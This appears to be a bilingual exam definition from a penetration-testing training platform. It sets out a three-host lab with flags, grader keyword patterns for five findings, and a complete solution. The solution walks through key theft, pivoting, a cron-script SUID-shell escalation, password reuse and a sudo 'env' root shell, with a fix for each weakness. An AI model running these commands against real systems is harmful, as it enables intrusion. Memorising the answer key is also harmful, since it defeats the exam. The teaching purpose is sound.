@@ -1,0 +1,265 @@
+id: elite-verix
+path: elite
+area: redteam
+level: esperto
+score: 9
+order: 0
+exam: true
+time_limit_min: 240
+reset_penalty: 15
+tags: [esame, elite, report]
+guides: [metodo, web-recon, privesc-linux, report]
+cwes: [538, 522, 732, 798, 269, 266]
+title: {it: "Esame Elite · Verix Logistica", en: "Elite exam · Verix Logistica"}
+summary:
+  it: "Il pentest finale: un'intera azienda, dalla ricognizione esterna fino al database di produzione, attraversando la rete interna. Nessun aiuto, con report."
+  en: "The final pentest: a whole company, from outside recon to the production database, pivoting through the internal network. No help, with a report."
+briefing:
+  it: |
+    **Incarico.** *Verix Logistica S.p.A.* ti affida il penetration test completo della sua
+    infrastruttura. Dall'esterno vedi un solo indirizzo, il server web in **DMZ 10.66.90.0/24**.
+    Dietro di esso c'e' la rete aziendale **corp 10.66.91.0/24**, che non raggiungi direttamente:
+    dovrai passare *attraverso* le macchine che comprometti. Obiettivo massimo: arrivare a **root
+    sul database di produzione**. Tutto cio' che e' fuori da queste due reti e' fuori scope.
+
+    **Cosa consegnare.** Cinque flag segnano i traguardi della catena (accesso iniziale, server
+    applicativo utente e root, database utente e root). Alla fine scrivi il **report** qui sotto:
+    per ogni problema indica *cosa* hai trovato, *dove*, *perche'* e' grave e *come* si corregge.
+    Il controllo automatico verifica che tu abbia documentato tutte e cinque le debolezze della catena.
+
+    **Regole d'esame**
+    - **240 minuti** di tempo effettivo: l'orologio si ferma se metti il lab in pausa.
+    - Nessun suggerimento. Ogni reset costa **15 punti**.
+    - La rete interna si raggiunge solo pivotando: imposta tu il percorso (port forwarding SSH,
+      proxy SOCKS, o lavorando dalla macchina di confine).
+  en: |
+    **Engagement.** *Verix Logistica S.p.A.* hires you for a full penetration test of its
+    infrastructure. From outside you see a single address, the web server in **DMZ 10.66.90.0/24**.
+    Behind it is the corporate network **corp 10.66.91.0/24**, which you cannot reach directly:
+    you must go *through* the machines you compromise. Top objective: **root on the production
+    database**. Anything outside these two networks is out of scope.
+
+    **What to deliver.** Five flags mark the milestones of the chain (initial access, the app server
+    as user and as root, the database as user and as root). At the end, write the **report** below:
+    for each issue state *what* you found, *where*, *why* it matters and *how* to fix it. The
+    automatic check verifies that you documented all five weaknesses in the chain.
+
+    **Exam rules**
+    - **240 minutes** of active time: the clock stops while the lab is paused.
+    - No hints. Each reset costs **15 points**.
+    - The internal network is reachable only by pivoting: set up the route yourself (SSH port
+      forwarding, a SOCKS proxy, or working from the edge machine).
+networks:
+  - {name: dmz, subnet: 10.66.90.0/24, attacker: true}
+  - {name: corp, subnet: 10.66.91.0/24}
+hosts:
+  - {name: edge, build: edge, hostname: www-verix, ips: {dmz: 10.66.90.10, corp: 10.66.91.10}, mem_mb: 64, cpus: 0.5}
+  - {name: app, build: app, hostname: app-verix, ips: {corp: 10.66.91.20}, mem_mb: 96, cpus: 0.5}
+  - {name: db, build: db, hostname: db-verix, ips: {corp: 10.66.91.30}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: foothold, title: {it: "Accesso iniziale (edge)", en: "Initial access (edge)"}, points: 40, host: edge, path: /home/deploy/user.txt, owner: "deploy:deploy", mode: "0600"}
+  - {id: app_user, title: {it: "Utente sul server applicativo", en: "User on the app server"}, points: 50, host: app, path: /home/svc/user.txt, owner: "svc:svc", mode: "0600"}
+  - {id: app_root, title: {it: "Root sul server applicativo", en: "Root on the app server"}, points: 60, host: app, path: /root/root.txt, owner: "root:root", mode: "0600"}
+  - {id: db_user, title: {it: "Utente sul database", en: "User on the database"}, points: 50, host: db, path: /home/dbadmin/user.txt, owner: "dbadmin:dbadmin", mode: "0600"}
+  - {id: crown, title: {it: "Root sul database (obiettivo finale)", en: "Root on the database (final objective)"}, points: 90, host: db, path: /root/root.txt, owner: "root:root", mode: "0600"}
+findings:
+  - id: exposed-key
+    points: 25
+    title: {it: "Chiave privata SSH esposta sul sito pubblico", en: "SSH private key exposed on the public site"}
+    keywords: ["chiave|key|id_|ed25519", "backup|webroot|web root|pubblic|public|espost|exposed|scaricabil|downloadable"]
+  - id: cleartext-creds
+    points: 25
+    title: {it: "Credenziali di servizio salvate in chiaro negli appunti", en: "Service credentials stored in cleartext in notes"}
+    keywords: ["password|credenzial|credential", "chiaro|cleartext|plaintext|nota|note|appunti|rete.txt|file"]
+  - id: app-cron
+    points: 25
+    title: {it: "Script di root via cron modificabile dal gruppo svc", en: "Root cron script writable by the svc group"}
+    keywords: ["cron", "scrivibil|writable|modificabil|permess|permission|gruppo|group"]
+  - id: password-reuse
+    points: 25
+    title: {it: "Stessa password riutilizzata tra applicativo e database", en: "Same password reused between the app and the database"}
+    keywords: ["riutil|riuso|reuse|reused|stessa password|same password", "db|database|dbadmin"]
+  - id: db-sudo
+    points: 25
+    title: {it: "Sudo senza password verso un binario che apre una shell", en: "Passwordless sudo to a shell-spawning binary"}
+    keywords: ["sudo", "env|gtfobins|nopasswd|shell|/usr/bin/env"]
+solution:
+  it: |
+    Catena completa, dall'esterno al database. L'attaccante parte sulla sola rete **DMZ**
+    (10.66.90.0/24); la rete **corp** (10.66.91.0/24) si raggiunge solo pivotando.
+
+    ## 1. Ricognizione esterna
+    ```
+    nmap -sV 10.66.90.0/24
+    ```
+    Un solo host, **10.66.90.10** (www-verix): 22 (SSH) e 80 (HTTP).
+    ```
+    curl http://10.66.90.10/robots.txt
+    ```
+    `Disallow: /backup/`. La cartella e' elencabile e contiene una **chiave privata SSH**:
+    ```
+    curl http://10.66.90.10/backup/
+    curl -O http://10.66.90.10/backup/deploy_ed25519
+    chmod 600 deploy_ed25519
+    ```
+
+    ## 2. Accesso iniziale (flag 1)
+    ```
+    ssh -i deploy_ed25519 deploy@10.66.90.10
+    cat ~/user.txt
+    cat ~/infra/rete.txt
+    ```
+    Gli appunti descrivono la rete interna: **app-verix 10.66.91.20**, **db-verix 10.66.91.30**,
+    e la **password dell'account di servizio svc** scritta in chiaro: `V3rix-Depl0y!`.
+
+    ## 3. Pivot verso la rete interna
+    `edge` e' su due reti (lo vedi con `ip a`): DMZ e corp. Instrada il traffico attraverso di lui.
+    Dalla tua macchina d'attacco, un proxy SOCKS sulla chiave di deploy:
+    ```
+    ssh -i deploy_ed25519 -D 1080 -N deploy@10.66.90.10 &
+    ```
+    e poi usa `proxychains` per i comandi verso 10.66.91.0/24 (oppure `ssh -J` / `ssh -L`).
+
+    ## 4. Server applicativo: utente (flag 2)
+    La password di svc e' riutilizzata per l'SSH di app-verix:
+    ```
+    proxychains ssh svc@10.66.91.20      # password: V3rix-Depl0y!
+    cat ~/user.txt
+    ```
+
+    ## 5. Server applicativo: root via cron (flag 3)
+    ```
+    id                       # svc fa parte del gruppo svc
+    cat /etc/cron.d/*
+    ls -l /opt/maint/rotate.sh
+    ```
+    Root esegue `/opt/maint/rotate.sh` ogni minuto, e il file e' `root:svc` con modo `0775`:
+    il gruppo svc puo' modificarlo. Aggiungi un comando e aspetta il giro di cron:
+    ```
+    echo 'cp /bin/bash /tmp/rb; chmod 4755 /tmp/rb' >> /opt/maint/rotate.sh
+    sleep 65; /tmp/rb -p -c 'id; cat /root/root.txt'
+    ```
+    In `/root/nota-db.txt` trovi l'accesso al database: `dbadmin` con password `V3rix-Depl0y!`
+    (la **stessa** del deploy e di svc).
+
+    ## 6. Database: utente (flag 4)
+    ```
+    proxychains ssh dbadmin@10.66.91.30   # password: V3rix-Depl0y!
+    cat ~/user.txt
+    ```
+
+    ## 7. Database: root, l'obiettivo finale (flag 5)
+    ```
+    sudo -l
+    ```
+    `(root) NOPASSWD: /usr/bin/env`. `env` puo' avviare un programma qualsiasi, quindi una shell
+    (vedi GTFOBins):
+    ```
+    sudo env /bin/sh
+    id; cat /root/root.txt
+    ```
+
+    ## 8. Il report
+    Il controllo cerca cinque debolezze. Per ciascuna: cosa, dove, perche', come si corregge.
+    - **Chiave SSH esposta** sotto `/backup/` sul web pubblico. *Fix:* togliere gli artefatti di
+      deploy dalla webroot, ruotare la chiave.
+    - **Password di servizio in chiaro** negli appunti di deploy. *Fix:* niente credenziali nei
+      file; usare un gestore di segreti.
+    - **Script di root via cron scrivibile** dal gruppo svc su app-verix. *Fix:* `root:root` e
+      `0755` sullo script e sulla cartella.
+    - **Stessa password** per svc (app) e dbadmin (db). *Fix:* una password distinta per servizio,
+      meglio chiavi dedicate.
+    - **Sudo senza password su `env`** su db-verix. *Fix:* rimuovere la regola; nessun binario
+      GTFOBins in NOPASSWD.
+
+    *Lezione:* nessuna di queste debolezze, da sola, dava il database. La **catena** si', e il
+    report deve raccontare la catena, non i singoli punti.
+  en: |
+    The full chain, from the outside to the database. The attacker starts on the **DMZ** network
+    only (10.66.90.0/24); the **corp** network (10.66.91.0/24) is reachable only by pivoting.
+
+    ## 1. External recon
+    ```
+    nmap -sV 10.66.90.0/24
+    ```
+    One host, **10.66.90.10** (www-verix): 22 (SSH) and 80 (HTTP).
+    ```
+    curl http://10.66.90.10/robots.txt
+    ```
+    `Disallow: /backup/`. The folder is listable and holds an **SSH private key**:
+    ```
+    curl http://10.66.90.10/backup/
+    curl -O http://10.66.90.10/backup/deploy_ed25519
+    chmod 600 deploy_ed25519
+    ```
+
+    ## 2. Initial access (flag 1)
+    ```
+    ssh -i deploy_ed25519 deploy@10.66.90.10
+    cat ~/user.txt
+    cat ~/infra/rete.txt
+    ```
+    The notes describe the internal network: **app-verix 10.66.91.20**, **db-verix 10.66.91.30**,
+    and the **svc service-account password** in cleartext: `V3rix-Depl0y!`.
+
+    ## 3. Pivot into the internal network
+    `edge` is on two networks (`ip a`): DMZ and corp. Route traffic through it. From your attacker
+    box, a SOCKS proxy over the deploy key:
+    ```
+    ssh -i deploy_ed25519 -D 1080 -N deploy@10.66.90.10 &
+    ```
+    then use `proxychains` for commands toward 10.66.91.0/24 (or `ssh -J` / `ssh -L`).
+
+    ## 4. App server: user (flag 2)
+    The svc password is reused for app-verix's SSH:
+    ```
+    proxychains ssh svc@10.66.91.20      # password: V3rix-Depl0y!
+    cat ~/user.txt
+    ```
+
+    ## 5. App server: root via cron (flag 3)
+    ```
+    id                       # svc is in the svc group
+    cat /etc/cron.d/*
+    ls -l /opt/maint/rotate.sh
+    ```
+    Root runs `/opt/maint/rotate.sh` every minute, and the file is `root:svc` with mode `0775`:
+    the svc group can edit it. Append a command and wait for the cron tick:
+    ```
+    echo 'cp /bin/bash /tmp/rb; chmod 4755 /tmp/rb' >> /opt/maint/rotate.sh
+    sleep 65; /tmp/rb -p -c 'id; cat /root/root.txt'
+    ```
+    `/root/nota-db.txt` holds the database access: `dbadmin` with password `V3rix-Depl0y!`
+    (the **same** as deploy and svc).
+
+    ## 6. Database: user (flag 4)
+    ```
+    proxychains ssh dbadmin@10.66.91.30   # password: V3rix-Depl0y!
+    cat ~/user.txt
+    ```
+
+    ## 7. Database: root, the final objective (flag 5)
+    ```
+    sudo -l
+    ```
+    `(root) NOPASSWD: /usr/bin/env`. `env` can start any program, hence a shell (see GTFOBins):
+    ```
+    sudo env /bin/sh
+    id; cat /root/root.txt
+    ```
+
+    ## 8. The report
+    The check looks for five weaknesses. For each: what, where, why, how to fix.
+    - **Exposed SSH key** under `/backup/` on the public web server. *Fix:* remove deploy artifacts
+      from the web root, rotate the key.
+    - **Cleartext service password** in deploy's notes. *Fix:* no credentials in files; use a
+      secrets manager.
+    - **Writable root cron script** by the svc group on app-verix. *Fix:* `root:root` and `0755`
+      on the script and its folder.
+    - **Same password** for svc (app) and dbadmin (db). *Fix:* a distinct password per service,
+      better dedicated keys.
+    - **Passwordless sudo on `env`** on db-verix. *Fix:* drop the rule; no GTFOBins binary in
+      NOPASSWD.
+
+    *Lesson:* none of these weaknesses, alone, gave up the database. The **chain** did, and the
+    report must tell the chain, not the isolated points.
